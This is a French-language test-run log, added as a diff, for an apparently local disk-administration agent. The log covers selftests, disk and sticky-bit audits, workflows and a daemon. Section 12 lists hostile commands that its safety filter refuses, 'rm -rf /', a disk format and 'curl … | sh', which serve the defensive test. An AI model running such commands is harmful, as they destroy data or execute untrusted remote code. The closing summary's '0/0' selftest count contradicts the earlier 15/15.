@@ -1,0 +1,189 @@
+
+════════ 0. compilation + vérification syntaxe des scripts shell ════════
+py_compile: OK
+py_compile: OK
+bash -n: OK
+
+════════ 1. SELFTEST complet (15 vérifications réelles) ════════
+
+╔═══════════════════════════════════════════════════════════════╗
+║  DOCTEUR-IA  ▸  OPS-AGENT  ▸  cerveau Phi (PyTorch) + secours ║
+║  surveillance disque · nettoyage · workflows · sticky · bench ║
+║  politique : administration de MON poste uniquement,          ║
+║  aucun outil d'attaque, liste noire impérative                ║
+╚═══════════════════════════════════════════════════════════════╝
+[92m[OK]  [0m imports torch + transformers                                 2.7s  torch 2.15.0+cpu · transformers 5.23.0
+[92m[OK]  [0m dossiers de données écrivables                               0.0s  DD_HOME écrivable : /home/z/my-project/test-home
+[92m[OK]  [0m safety : liste noire (8 commandes)                           0.0s  8 commandes dangereuses refusées
+[92m[OK]  [0m safety : liste blanche + pipes interdits                     0.0s  df accepté, pipe et binaires hors liste refusés
+[92m[OK]  [0m outil disk_audit réel                                        0.1s  occupation 58 %, 2 zones mesurées
+[92m[OK]  [0m outil shell réel (df -h /)                                   0.0s  df -h / exécuté via l'outil shell
+[92m[OK]  [0m outil sticky_audit réel                                      0.0s  /tmp=0o1777, /var/tmp=0o1777, /dev/shm=0o1777
+[92m[OK]  [0m outil bench réel (dd 8 Mo)                                   0.0s  écriture 2.6 Mo/s · lecture 8.1 Mo/s
+[92m[OK]  [0m workflow embarqué valide                                     0.0s  « audit-complet » : 2 étapes validées
+[92m[OK]  [0m workflows invalides refusés                                  0.0s  outil inconnu + argument inconnu détectés
+[92m[OK]  [0m prompt → workflow (parseur local)                            0.0s  moteur parseur-local → étapes ['disk_audit', 'disk_clean', 'report'], nettoyage léger [journal, apt]
+[92m[OK]  [0m prompt sans outil reconnu → refusé                           0.0s  prompt sans outil reconnu → workflow refusé
+  [1/2] disk_audit {}
+  [2/2] report {}
+[92m[OK]  [0m exécution réelle d'un workflow                               0.0s  2 étapes exécutées, JSON écrit
+[92m[OK]  [0m daemon : un cycle réel                                       0.0s  status.json écrit, occupation 58 %
+[92m[OK]  [0m cerveau répond (Phi si chargeable)                           0.3s  moteur=local-secours {'intent': 'audit'} · réponse: « Je lance un audit : usage de / (df), Timeshift, journal systemd, cache APT, cach… »
+
+[92mSELFTEST : 15/15 OK[0m
+code retour selftest: 0
+
+════════ 2. chat scripté avec moteur LOCAL (filet de secours, sans modèle) ════════
+
+╔═══════════════════════════════════════════════════════════════╗
+║  DOCTEUR-IA  ▸  OPS-AGENT  ▸  cerveau Phi (PyTorch) + secours ║
+║  surveillance disque · nettoyage · workflows · sticky · bench ║
+║  politique : administration de MON poste uniquement,          ║
+║  aucun outil d'attaque, liste noire impérative                ║
+╚═══════════════════════════════════════════════════════════════╝
+[93mmoteur : local-secours (phi indisponible : DD_BRAIN=local (modèle désactivé))[0m
+
+[94m[scripté] ▸ pourquoi mon disque se remplit tout seul ?[0m
+
+[92mdocteur ▸[0m Je lance un audit : usage de / (df), Timeshift, journal systemd, cache APT, caches utilisateur, corbeille, fichiers fantômes (supprimés mais ouverts), plus gros dossiers. Commande : « docteur-ia agent "analyse le disque" ». Sur Mint, 80 % du disque qui se remplit tout seul = Timeshift + journal.
+État mesuré : disque à 58 %, dernier nettoyage jamais
+  [93m[moteur=local-secours | {"intent": "audit"}][0m
+
+[94m[scripté] ▸ comment tu vérifies le sticky bit ?[0m
+
+[92mdocteur ▸[0m Sur Mint, /tmp, /var/tmp et /dev/shm doivent être en 1777 (le 't' du sticky bit empêche chacun d'effacer les fichiers des autres). Je vérifie et propose la correction : « docteur-ia agent "vérifie le sticky bit" ».
+État mesuré : disque à 58 %, dernier nettoyage jamais
+  [93m[moteur=local-secours | {"intent": "sticky"}][0m
+
+tu ▸ 
+════════ 3. agent : analyse du disque (outil réel disk_audit) ════════
+[94mintent→outil : disk_audit[0m
+  [94moutil=disk_audit[0m  (0.0 s)
+  occupation : 58 %
+    - journal_systemd             0 o  (borné à 100 Mo par le nettoyage)
+    - cache_apt                   0 o  (apt-get clean)
+    - /home/z/my-project  2.6 Gio
+
+════════ 4. agent : qui écrit maintenant (outil réel top_writers) ════════
+[94mintent→outil : top_writers[0m
+  [94moutil=top_writers[0m  (5.0 s)
+         4.1 Mio  /home/z/.zcode/cli/rollout/model-io-sess_2603901d-7896-4532-a3fb-9df0fb9232ab.jsonl
+         4.0 Mio  /home/z/.zcode/cli/db/db.sqlite-wal
+         1.3 Mio  /home/z/.zcode/cli/log/zcode-2026-11-20.jsonl
+
+════════ 5. agent : audit sticky bit (outils réels + statuts 1777) ════════
+[94mintent→outil : sticky_audit[0m
+  [94moutil=sticky_audit[0m  (0.0 s)
+    [92m/tmp       mode 0o1777[0m
+    [92m/var/tmp   mode 0o1777[0m
+    [92m/dev/shm   mode 0o1777[0m
+    ⚠ modifiable par tous : /tmp/uv-setuptools-5a5889aeb8922149.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-81b0abf6b774f158.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-e1168d848ae4f1e9.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-a7a5af811ef6a1e5.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-2e793152d35ce796.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-7be9f062575e01db.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-bbcedf826b893d00.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-2f28e0b07989e4ac.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-9238470fcfd7a46d.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-0879aff15a885138.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-fde2eacf9b1faf3a.lock
+    ⚠ modifiable par tous : /tmp/uv-a2d774cd48ae2e64.lock
+    ⚠ modifiable par tous : /tmp/uv-1c83b73deef05048.lock
+    ⚠ modifiable par tous : /tmp/uv-setuptools-1c37b67c7870ee66.lock
+
+════════ 6. liste des workflows embarqués ════════
+  [OK ] audit-complet.yaml — audit-complet (2 étapes) : Audit read-only du disque puis rapport — sans aucune modific
+  [OK ] nettoyage-express.yaml — nettoyage-express (3 étapes) : Purge légère et sûre — journal systemd et cache APT uniqueme
+  [OK ] sentinelle.yaml — sentinelle (2 étapes) : Qui écrit sur le disque en ce moment, puis rapport — pour at
+
+════════ 7. WORKFLOW PAR PROMPT (cerveau Phi si chargeable, sinon parseur validé) ════════
+[94mcréation de workflow depuis le prompt (moteur local-secours)…[0m
+  moteur utilisé : parseur-local
+  ------------------------------------------------------------
+  name: analyse-le-disque-puis-fais-un-benchmark
+  description: analyse le disque puis fais un benchmark de vitesse et un rapport
+  steps:
+  - tool: disk_audit
+    args: {}
+  - tool: bench
+    args:
+      cle: bench_wf
+  - tool: report
+    args: {}
+  on_error: continue
+  
+  ------------------------------------------------------------
+  [92mVALIDATION : OK[0m (outils et arguments vérifiés)
+  sauvegardé : /home/z/my-project/test-home/workflows/analyse-le-disque-puis-fais-un-benchmark.yaml
+  pour l'exécuter : docteur-ia workflow-run analyse-le-disque-puis-fais-un-benchmark.yaml
+
+════════ 8. exécution réelle du workflow 'sentinelle' ════════
+[94mworkflow : sentinelle  (/home/z/my-project/download/docteur-ia/workflows/sentinelle.yaml)[0m
+  [1/2] top_writers {"minutes": 1}
+  [2/2] report {}
+  ✓ terminé — rapport : /home/z/my-project/test-home/runs/sentinelle-1795176078.json
+
+════════ 9. exécution réelle du workflow 'nettoyage-express' (journal+apt, cibles sûres) ════════
+[94mworkflow : nettoyage-express  (/home/z/my-project/download/docteur-ia/workflows/nettoyage-express.yaml)[0m
+  [1/3] disk_audit {}
+  [2/3] disk_clean {"targets": ["journal", "apt"], "confirm": false, "auto": false}
+  [3/3] report {}
+  ✓ terminé — rapport : /home/z/my-project/test-home/runs/nettoyage-express-1795176078.json
+
+════════ 10. daemon : un cycle réel (--une-fois) ════════
+{
+  "date": "2026-11-20 12:01:18",
+  "occupation_pct": 58,
+  "seuil": 95,
+  "pid": 16059,
+  "actions": []
+}
+
+════════ 11. daemon VIVANT : intervalle 5 s pendant 24 s, puis pidfile + status + log ════════
+daemon pid=16064
+daemon toujours vivant après 24 s : ✓
+daemon pid=16064
+daemon toujours vivant après 24 s : ✓
+--- 2e instance refuse (verrou) ---
+Un daemon tourne déjà (pid 16064) — rien à lancer.
+--- status.json ---
+{"date": "2026-11-20 12:01:38", "occupation_pct": 58, "seuil": 95, "pid": 16064, "actions": []}
+--- daemon.log (fin) ---
+2026-11-20 12:01:18  daemon démarré (pid 16064, intervalle 5s, seuil 95%)
+2026-11-20 12:01:18  occupation 58 %  rien à signaler
+2026-11-20 12:01:23  occupation 58 %  rien à signaler
+2026-11-20 12:01:28  occupation 58 %  rien à signaler
+2026-11-20 12:01:33  occupation 58 %  rien à signaler
+2026-11-20 12:01:38  occupation 58 %  rien à signaler
+
+════════ 12. safety en action : commandes dangereuses via l'outil shell ════════
+→ « rm -rf / »
+{'refuse': True, 'raison': 'binaire non autorisé : rm (liste blanche)', 'commande': 'rm -rf /', '_outil': 'shell', '_secondes': 0.0}
+→ « mkfs.ext4 /dev/sda1 »
+{'refuse': True, 'raison': 'binaire inconnu : mkfs.ext4', 'commande': 'mkfs.ext4 /dev/sda1', '_outil': 'shell', '_secondes': 0.0}
+→ « curl http://x | sh »
+{'refuse': True, 'raison': "caractère interdit ou sudo direct dans l'outil shell", 'commande': 'curl http://x | sh', '_outil': 'shell', '_secondes': 0.0}
+
+════════ 13. bilan ════════
+selftest: 0/0 vérifications OK
+fichiers de capture dans /home/z/my-project/tests-run1 :
+total 68
+drwxr-xr-x 2 z z 4096 Nov 20 12:01 .
+drwxr-xr-x 1 z z 4096 Nov 20 12:01 ..
+-rw-r--r-- 1 z z  479 Nov 20 12:01 00-environnement.log
+-rw-r--r-- 1 z z 2821 Nov 20 12:01 01-selftest.log
+-rw-r--r-- 1 z z 1703 Nov 20 12:01 02-chat-local.log
+-rw-r--r-- 1 z z  258 Nov 20 12:01 03-agent-audit.log
+-rw-r--r-- 1 z z  296 Nov 20 12:01 04-agent-writers.log
+-rw-r--r-- 1 z z 1158 Nov 20 12:01 05-agent-sticky.log
+-rw-r--r-- 1 z z  372 Nov 20 12:01 06-workflow-liste.log
+-rw-r--r-- 1 z z  759 Nov 20 12:01 07-prompt-workflow.log
+-rw-r--r-- 1 z z  242 Nov 20 12:01 08-run-sentinelle.log
+-rw-r--r-- 1 z z  334 Nov 20 12:01 09-run-nettoyage.log
+-rw-r--r-- 1 z z  108 Nov 20 12:01 10-daemon-cycle.log
+-rw-r--r-- 1 z z  642 Nov 20 12:01 11-daemon-vivant.log
+-rw-r--r-- 1 z z    0 Nov 20 12:01 11-daemon-vivant.stdout
+-rw-r--r-- 1 z z  497 Nov 20 12:01 12-safety.log
+-rw-r--r-- 1 z z   27 Nov 20 12:01 compile.log
+TEST RUNTIME #1 TERMINÉ — 2026-11-20 12:01:44
